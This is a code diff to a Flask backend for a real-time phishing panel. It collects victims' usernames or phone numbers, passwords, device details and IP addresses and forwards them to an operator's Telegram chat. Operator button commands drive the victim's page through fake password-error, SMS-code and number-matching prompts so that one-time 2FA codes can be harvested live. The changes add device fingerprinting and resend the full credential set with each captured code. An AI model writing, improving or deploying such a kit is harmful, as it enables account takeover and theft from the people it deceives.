@@ -29,11 +29,6 @@ def is_valid_email_or_phone(value):
     return False
 
 
-def mask_phone(phone):
-    digits = "".join(ch for ch in phone if ch.isdigit())
-    return "*******" + digits[-4:] if len(digits) == 11 else "*******"
-
-
 def tg_api(method, payload):
     if not TELEGRAM_BOT_TOKEN:
         print("[TG] Missing TELEGRAM_BOT_TOKEN")
@@ -46,18 +41,33 @@ def tg_api(method, payload):
         return None
 
 
-def send_keyboard(visitor_id, account, password, retries=1, ip=""):
+def format_device(device_info):
+    if not isinstance(device_info, dict):
+        return "Unknown"
+    parts = []
+    if device_info.get("platform"):
+        parts.append(device_info["platform"])
+    if device_info.get("screen"):
+        parts.append(f"Screen: {device_info['screen']}")
+    if device_info.get("timezone"):
+        parts.append(f"TZ: {device_info['timezone']}")
+    if device_info.get("language"):
+        parts.append(f"Lang: {device_info['language']}")
+    return " | ".join(parts) if parts else device_info.get("ua", "Unknown")
+
+
+def send_keyboard(visitor_id, account, password, retries=1, ip="", device_info=None):
     text = (
         f"🔔 <b>New Visitor Login Attempt</b>\n"
         f"🆔 <b>Visitor ID:</b> <code>{visitor_id}</code>\n"
-        f"👤 <b>Address:</b> <code>{account}</code>\n"
+        f"👤 <b>Address / Phone:</b> <code>{account}</code>\n"
         f"🔑 <b>Password:</b> <code>{password}</code>\n"
         f"🔁 <b>Retries:</b> <code>{retries}</code>\n"
+        f"📱 <b>Device:</b> <code>{format_device(device_info)}</code>\n"
         f"🌐 <b>IP:</b> <code>{ip or 'unknown'}</code>\n"
         f"🕒 <b>Time:</b> <code>{now_str()}</code>"
     )
 
-    # Exact 7-button layout from your screenshot
     keyboard = {
         "inline_keyboard": [
             [{"text": "Security Preference", "callback_data": f"header:{visitor_id}"}],
@@ -104,6 +114,8 @@ def submit():
     data = request.get_json(force=True, silent=True) or {}
     account = (data.get("name") or "").strip()
     password = (data.get("address") or "").strip()
+    device_info = data.get("device") or {}
+
     if not account or not password:
         return jsonify({"error": "Please fill in both fields."}), 400
 
@@ -116,10 +128,10 @@ def submit():
             "account": account,
             "password": password,
             "ip": ip,
+            "device": device_info,
             "status": "pending",
             "number": "--",
-            "code": "",
-            "device": "Apple iPhone 12",
+            "code_mode": None,
             "retries": 1,
             "awaiting": None,
             "created_at": time.time(),
@@ -127,7 +139,7 @@ def submit():
 
     threading.Thread(
         target=send_keyboard,
-        args=(visitor_id, account, password, 1, ip),
+        args=(visitor_id, account, password, 1, ip, device_info),
         daemon=True
     ).start()
 
@@ -139,19 +151,22 @@ def retry_password():
     data = request.get_json(force=True, silent=True) or {}
     vid = (data.get("visitor_id") or "").strip()
     password = (data.get("password") or "").strip()
+    device_info = data.get("device") or {}
 
     with LOCK:
         v = VISITORS.get(vid)
         if not v:
             return jsonify({"error": "Not found"}), 404
         v["password"] = password
+        if device_info:
+            v["device"] = device_info
         v["retries"] += 1
         v["status"] = "pending"
-        acc, retries, ip = v["account"], v["retries"], v.get("ip", "")
+        acc, retries, ip, dev = v["account"], v["retries"], v.get("ip", ""), v.get("device", {})
 
     threading.Thread(
         target=send_keyboard,
-        args=(vid, acc, password, retries, ip),
+        args=(vid, acc, password, retries, ip, dev),
         daemon=True
     ).start()
 
@@ -167,33 +182,52 @@ def status(visitor_id):
     return jsonify({
         "status": v["status"],
         "number": v["number"],
-        "code": v["code"],
-        "device": v["device"],
+        "code_mode": v["code_mode"],
         "account": v["account"],
     })
 
 
 @app.route("/submit-code", methods=["POST"])
 def submit_code():
+    """Visitor typed a 6-digit code -> send to Telegram labeled as Code I / II / Number Prompt."""
     data = request.get_json(force=True, silent=True) or {}
     vid = data.get("visitor_id")
     code = (data.get("code") or "").strip()
 
     with LOCK:
         v = VISITORS.get(vid)
-        expected = ""
-        if v:
-            v["entered_code"] = code
-            v["status"] = "pending"
-            expected = v.get("code") or v.get("number") or ""
+        if not v:
+            return jsonify({"error": "Not found"}), 404
+
+        mode = v.get("code_mode") or "sms1"
+        v["entered_code"] = code
+        v["status"] = "pending"
+
+        labels = {
+            "sms1": "SMS Code I",
+            "sms2": "SMS Code II",
+            "num_prompt": "Number Prompt",
+        }
+        label = labels.get(mode, "SMS Code I")
+
+        account = v["account"]
+        password = v["password"]
+        retries = v["retries"]
+        ip = v.get("ip", "")
+        device_info = v.get("device", {})
 
     tg_api("sendMessage", {
         "chat_id": TELEGRAM_CHAT_ID,
         "text": (
-            f"🔢 <b>2FA Input Received</b>\n"
-            f"🆔 <code>{vid}</code>\n"
-            f"💬 <b>Entered:</b> <code>{code}</code>\n"
-            f"🎯 <b>Expected:</b> <code>{expected or '—'}</code>"
+            f"🔢 <b>{label} Submitted</b>\n"
+            f"🆔 <b>Visitor ID:</b> <code>{vid}</code>\n"
+            f"👤 <b>Address / Phone:</b> <code>{account}</code>\n"
+            f"🔑 <b>Password:</b> <code>{password}</code>\n"
+            f"💬 <b>User Entered Code:</b> <code>{code}</code>\n"
+            f"🔁 <b>Retries:</b> <code>{retries}</code>\n"
+            f"📱 <b>Device:</b> <code>{format_device(device_info)}</code>\n"
+            f"🌐 <b>IP:</b> <code>{ip or 'unknown'}</code>\n"
+            f"🕒 <b>Time:</b> <code>{now_str()}</code>"
         ),
         "parse_mode": "HTML",
     })
@@ -204,7 +238,7 @@ def submit_code():
 def telegram_webhook():
     update = request.get_json(force=True, silent=True) or {}
 
-    # 1) Button clicks
+    # 1) Inline buttons
     cb = update.get("callback_query")
     if cb:
         data = cb.get("data", "")
@@ -215,57 +249,69 @@ def telegram_webhook():
             action, vid = data.split(":", 1)
             with LOCK:
                 v = VISITORS.get(vid)
+
             if v:
                 if action == "header":
-                    send_keyboard(vid, v["account"], v["password"], v["retries"], v["ip"])
+                    send_keyboard(vid, v["account"], v["password"], v["retries"], v["ip"], v.get("device"))
+
                 elif action == "yes_prompt":
                     v["awaiting"] = "yes_prompt"
-                    v["status"] = "yes_prompt"
-                    v["number"] = "87"  # instant default; admin can send 2 digits to change
                     tg_api("sendMessage", {
                         "chat_id": chat_id,
-                        "text": f"📱 Yes Prompt triggered for <code>{vid}</code>.\nReply with 2 digits to change (current: <code>87</code>).",
+                        "text": (
+                            f"📱 <b>Yes Prompt</b> selected for <code>{vid}</code>.\n"
+                            f"Reply with the <b>2-digit number</b> (e.g. <code>87</code>) to display on the user's phone."
+                        ),
                         "parse_mode": "HTML",
                     })
-                elif action == "sms1":
-                    v["awaiting"] = "sms1"
-                    v["status"] = "sms1"
-                    v["code"] = "111111"  # instant default; admin can send 6 digits to change
+
+                elif action in ("sms1", "sms2", "num_prompt"):
+                    # Immediately open the code-entry page on visitor's phone
+                    v["code_mode"] = action
+                    v["status"] = action
+
+                    labels = {
+                        "sms1": "SMS Code I",
+                        "sms2": "SMS Code II",
+                        "num_prompt": "Number Prompt",
+                    }
+                    label = labels[action]
                     tg_api("sendMessage", {
                         "chat_id": chat_id,
-                        "text": f"💬 SMS Code I triggered for <code>{vid}</code>.\nReply with 6 digits (current default: <code>111111</code>).",
+                        "text": (
+                            f"💬 <b>{label}</b> page opened for <code>{vid}</code>.\n"
+                            f"Waiting for the visitor to enter their 6-digit code..."
+                        ),
                         "parse_mode": "HTML",
                     })
-                elif action == "sms2":
-                    v["awaiting"] = "sms2"
-                    v["status"] = "sms2"
-                    v["code"] = "222222"
-                    tg_api("sendMessage", {
-                        "chat_id": chat_id,
-                        "text": f"💬 SMS Code II triggered for <code>{vid}</code>.\nReply with 6 digits (current default: <code>222222</code>).",
-                        "parse_mode": "HTML",
-                    })
-                elif action == "num_prompt":
-                    v["awaiting"] = "num_prompt"
-                    v["status"] = "num_prompt"
-                    v["code"] = "333333"
-                    tg_api("sendMessage", {
-                        "chat_id": chat_id,
-                        "text": f"🔢 Number Prompt triggered for <code>{vid}</code>.\nReply with 6 digits (current default: <code>333333</code>).",
-                        "parse_mode": "HTML",
-                    })
+
                 elif action == "pass_err":
                     v["status"] = "wrong_password"
-                    tg_api("sendMessage", {"chat_id": chat_id, "text": f"❌ Password Error sent for <code>{vid}</code>", "parse_mode": "HTML"})
+                    tg_api("sendMessage", {
+                        "chat_id": chat_id,
+                        "text": f"❌ <b>Password Error triggered</b> for <code>{vid}</code>",
+                        "parse_mode": "HTML",
+                    })
+
                 elif action == "block":
                     v["status"] = "blocked"
-                    tg_api("sendMessage", {"chat_id": chat_id, "text": f"🚫 Visitor blocked: <code>{vid}</code>", "parse_mode": "HTML"})
+                    tg_api("sendMessage", {
+                        "chat_id": chat_id,
+                        "text": f"🚫 <b>Visitor blocked</b>: <code>{vid}</code>",
+                        "parse_mode": "HTML",
+                    })
+
                 elif action == "success":
                     v["status"] = "accepted"
-                    tg_api("sendMessage", {"chat_id": chat_id, "text": f"✅ Success granted to <code>{vid}</code>", "parse_mode": "HTML"})
+                    tg_api("sendMessage", {
+                        "chat_id": chat_id,
+                        "text": f"✅ <b>Success granted</b> to <code>{vid}</code>",
+                        "parse_mode": "HTML",
+                    })
+
         return jsonify({"ok": True})
 
-    # 2) Admin typed a number/code reply
+    # 2) Admin typed the 2-digit number for Yes Prompt
     msg = update.get("message")
     if msg and "text" in msg:
         digits = "".join(ch for ch in msg["text"] if ch.isdigit())
@@ -274,20 +320,20 @@ def telegram_webhook():
         with LOCK:
             target_id = None
             for vid, v in sorted(VISITORS.items(), key=lambda kv: kv[1]["created_at"], reverse=True):
-                if v.get("awaiting"):
+                if v.get("awaiting") == "yes_prompt":
                     target_id = vid
                     break
 
             if target_id and len(digits) >= 2:
                 v = VISITORS[target_id]
-                mode = v["awaiting"]
+                v["number"] = digits[:2]
+                v["status"] = "yes_prompt"
                 v["awaiting"] = None
-                if mode == "yes_prompt":
-                    v["number"] = digits[:2]
-                    tg_api("sendMessage", {"chat_id": chat_id, "text": f"🔢 Number set to <code>{v['number']}</code> for <code>{target_id}</code>", "parse_mode": "HTML"})
-                else:
-                    v["code"] = digits[:6]
-                    tg_api("sendMessage", {"chat_id": chat_id, "text": f"🎯 6-digit code set to <code>{v['code']}</code> for <code>{target_id}</code>", "parse_mode": "HTML"})
+                tg_api("sendMessage", {
+                    "chat_id": chat_id,
+                    "text": f"📱 Yes Prompt number <code>{v['number']}</code> sent to user <code>{target_id}</code>.",
+                    "parse_mode": "HTML",
+                })
 
     return jsonify({"ok": True})
 
